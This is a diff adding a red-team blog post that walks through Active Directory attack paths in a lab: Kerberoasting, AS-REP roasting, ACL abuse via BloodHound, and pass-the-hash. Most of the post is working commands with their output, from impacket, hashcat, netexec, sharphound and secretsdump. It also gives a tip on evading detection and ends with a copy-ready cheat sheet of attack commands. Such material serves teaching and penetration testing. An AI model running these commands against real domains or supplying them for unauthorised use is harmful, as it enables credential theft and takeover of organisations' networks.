@@ -1,0 +1,112 @@
+---
+title: "Active Directory Attack Paths: From Domain User to Domain Admin"
+date: "2026-05-20"
+excerpt: "A methodical walkthrough of common Active Directory attack paths — Kerberoasting, AS-REP Roasting, ACL abuse, and Pass-the-Hash — using real tools in a lab environment."
+tags: ["red-team", "active-directory", "tool"]
+published: true
+---
+
+Active Directory is the authentication and authorization backbone of most enterprise environments. It's also a treasure map for attackers. Once you have a foothold — even as a low-privileged domain user — there are well-documented paths to Domain Admin.
+
+This post covers the most common ones, in rough order of likelihood and ease.
+
+## Setup
+
+All of this was done in a personal lab environment: a Windows Server 2022 DC with a handful of workstations, intentionally misconfigured to be vulnerable to these attacks.
+
+Tools used:
+- `impacket` suite
+- `bloodhound` + `sharphound`
+- `crackmapexec`/`netexec`
+- `rubeus`
+- `mimikatz`
+
+<TerminalOutput>
+$ netexec smb 192.168.1.0/24 -u '' -p '' --shares
+SMB   192.168.1.10  445  DC01  [*] Windows Server 2022 Build 20348
+SMB   192.168.1.10  445  DC01  [+] \: (Guest)
+</TerminalOutput>
+
+## 1. Kerberoasting
+
+Any domain user can request a Kerberos service ticket (TGS) for any service account that has a Service Principal Name (SPN) set. These tickets are encrypted with the service account's NTLM hash — which you can then crack offline.
+
+### Finding SPNs
+
+<TerminalOutput>
+$ impacket-GetUserSPNs corp.local/lowuser:Password123 -dc-ip 192.168.1.10
+ServicePrincipalName          Name       MemberOf
+----------------------------  ---------  --------
+HTTP/webserver.corp.local     svcWeb     
+MSSQL/dbserver.corp.local     svcSQL     
+</TerminalOutput>
+
+### Requesting and Cracking
+
+<TerminalOutput>
+$ impacket-GetUserSPNs corp.local/lowuser:Password123 -dc-ip 192.168.1.10 -request -outputfile hashes.txt
+
+$ hashcat -m 13100 hashes.txt /usr/share/wordlists/rockyou.txt
+$krb5tgs$23$*svcSQL*...:Summer2024!
+</TerminalOutput>
+
+<Callout type="warning">
+Kerberoasting leaves a 4769 event log entry on the DC for each ticket requested. Modern defenses often detect bulk requests. Request one at a time if being stealthy.
+</Callout>
+
+## 2. AS-REP Roasting
+
+Similar to Kerberoasting, but targets accounts with "Do not require Kerberos preauthentication" set. You don't even need credentials — you can do this unauthenticated.
+
+<TerminalOutput>
+$ impacket-GetNPUsers corp.local/ -usersfile users.txt -no-pass -dc-ip 192.168.1.10
+$krb5asrep$23$backup_svc@CORP.LOCAL:...
+</TerminalOutput>
+
+<MitreTechnique id="T1558.004" />
+
+## 3. ACL Abuse (the sneaky one)
+
+BloodHound is the tool that makes this tractable. After running SharpHound and importing the data, you can visualize attack paths that would take hours to find manually.
+
+Common misconfigured ACLs:
+- `GenericWrite` over a user → reset their password / set SPN
+- `WriteDACL` over a group → add yourself to it
+- `DCSync` rights → pull all hashes
+
+<Callout type="tip">
+In BloodHound, use "Find Shortest Paths to Domain Admins" as your starting query. This often surfaces non-obvious paths through nested group memberships and ACL edges.
+</Callout>
+
+## 4. Pass-the-Hash
+
+Once you have an NTLM hash (via Kerberoasting crack, secretsdump, or mimikatz), you can often authenticate without knowing the plaintext password.
+
+<TerminalOutput>
+$ netexec smb 192.168.1.0/24 -u Administrator -H aad3b435b51404eeaad3b435b51404ee:5c7132a945b0a9a2a54f10e9e2d66c4e --local-auth
+SMB   192.168.1.11  445  WORKSTATION01  [+] WORKSTATION01\Administrator:5c7132... (Pwn3d!)
+</TerminalOutput>
+
+<MitreTechnique id="T1550.002" />
+
+## Conclusion
+
+This is the beginning of the AD attack surface, not the end. DCSync, Golden Ticket, Silver Ticket, Kerberos delegation attacks, ADCS ESC1-8 — each of these is its own rabbit hole.
+
+The common thread: **BloodHound first, always.** Map the environment before picking a path. Random enumeration wastes time; graph analysis surfaces the fastest route.
+
+<Spoiler label="Quick reference: most common AD attack commands">
+```bash
+# Kerberoast
+impacket-GetUserSPNs domain/user:pass -dc-ip IP -request
+
+# AS-REP Roast
+impacket-GetNPUsers domain/ -usersfile users.txt -no-pass -dc-ip IP
+
+# BloodHound collection
+sharphound.exe -c All
+
+# DCSync (if you have DCSync rights)
+impacket-secretsdump domain/user:pass@DC_IP
+```
+</Spoiler>
